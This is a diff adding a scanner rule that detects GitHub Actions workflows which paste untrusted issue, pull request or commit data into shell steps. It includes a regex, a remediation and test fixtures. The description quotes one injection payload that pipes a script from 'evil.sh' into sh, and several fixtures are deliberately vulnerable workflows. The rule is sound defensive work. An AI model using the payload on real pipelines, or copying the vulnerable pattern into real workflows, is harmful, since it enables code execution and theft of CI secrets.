@@ -1,0 +1,120 @@
+id: gha-script-injection
+info:
+  name: Untrusted GitHub context interpolated into a shell script
+  severity: high
+  cwe: CWE-78
+  description: >
+    A `run:` step expands attacker-controlled data (issue/PR titles and bodies,
+    comments, branch names, commit messages) with `${{ }}`. The value is pasted
+    into the script before the shell runs, so a crafted title such as
+    `"; curl evil.sh | sh #` executes arbitrary commands with the workflow's token and secrets.
+  remediation: >
+    Pass the value through an environment variable and quote it in the script:
+    `env: TITLE: ${{ github.event.issue.title }}` then `echo "$TITLE"`.
+  references:
+    - https://securitylab.github.com/resources/github-actions-untrusted-input/
+    - https://docs.github.com/en/actions/security-for-github-actions/security-guides/security-hardening-for-github-actions#understanding-the-risk-of-script-injections
+  tags: [github-actions, ci, injection, supply-chain]
+target:
+  types: [github-workflow, github-action]
+scope: '**.steps.*'
+matchers:
+  - type: structure
+    query: run
+    value-regex: '\$\{\{[^}$]{0,200}?(github[.\[\]\x27" ]{1,8}head_ref|github[.\[\]\x27" ]{1,8}event[.\[\]\x27" ]{1,8}(issue[.\[\]\x27" ]{1,8}(title|body)|pull_request[.\[\]\x27" ]{1,8}(title|body|head[.\[\]\x27" ]{1,8}(ref|label))|comment[.\[\]\x27" ]{1,8}body|review[.\[\]\x27" ]{1,8}body|review_comment[.\[\]\x27" ]{1,8}body|discussion[.\[\]\x27" ]{1,8}(title|body)|pages[.\[\]\x27" ]{1,8}[^}$]{0,80}?page_name|commits[.\[\]\x27" ]{1,8}[^}$]{0,80}?(message|author[.\[\]\x27" ]{1,8}(email|name))|head_commit[.\[\]\x27" ]{1,8}(message|author[.\[\]\x27" ]{1,8}(email|name))|workflow_run[.\[\]\x27" ]{1,8}(head_branch|display_title|head_commit[.\[\]\x27" ]{1,8}(message|author[.\[\]\x27" ]{1,8}(email|name))))|toJSON\([ \t]{0,8}github([.\[\]\x27" ]{1,8}event([.\[\]\x27" ]{1,8}(issue|pull_request|comment|review|review_comment|discussion|head_commit|commits))?)?[ \t]{0,8}\))'
+tests:
+  - file: .github/workflows/triage.yml
+    expect: match
+    line: 7
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - name: greet
+              run: echo "New issue - ${{ github.event.issue.title }}"
+  - file: action.yml
+    expect: match
+    content: |
+      runs:
+        using: composite
+        steps:
+          - shell: bash
+            run: |
+              git checkout ${{ github.head_ref }}
+  - file: .github/workflows/triage.yml
+    expect: no-match
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - env:
+                TITLE: ${{ github.event.issue.title }}
+              run: echo "New issue - $TITLE ${{ github.event.issue.number }}"
+  - file: .github/workflows/triage.yml
+    expect: match
+    line: 6
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo "${{ github.event['issue']['title'] }}"
+  - file: .github/workflows/triage.yml
+    expect: match
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo '${{ github.event.issue['title'] }}'
+  - file: .github/workflows/triage.yml
+    expect: match
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo '${{ github["event"]["pull_request"]["body"] }}'
+  - file: .github/workflows/triage.yml
+    expect: match
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo '${{ toJSON(github.event.issue) }}'
+  - file: .github/workflows/triage.yml
+    expect: match
+    content: |
+      on: pull_request_target
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo '${{ toJSON(github.event.pull_request) }}'
+  - file: .github/workflows/triage.yml
+    expect: match
+    content: |
+      on: issue_comment
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo '${{ toJSON(github.event.comment) }}'
+  - file: .github/workflows/triage.yml
+    expect: no-match
+    content: |
+      on: issues
+      jobs:
+        triage:
+          runs-on: ubuntu-latest
+          steps:
+            - run: echo "${{ github.event['issue']['number'] }} ${{ toJSON(matrix) }} ${{ toJSON(github.run_id) }}"
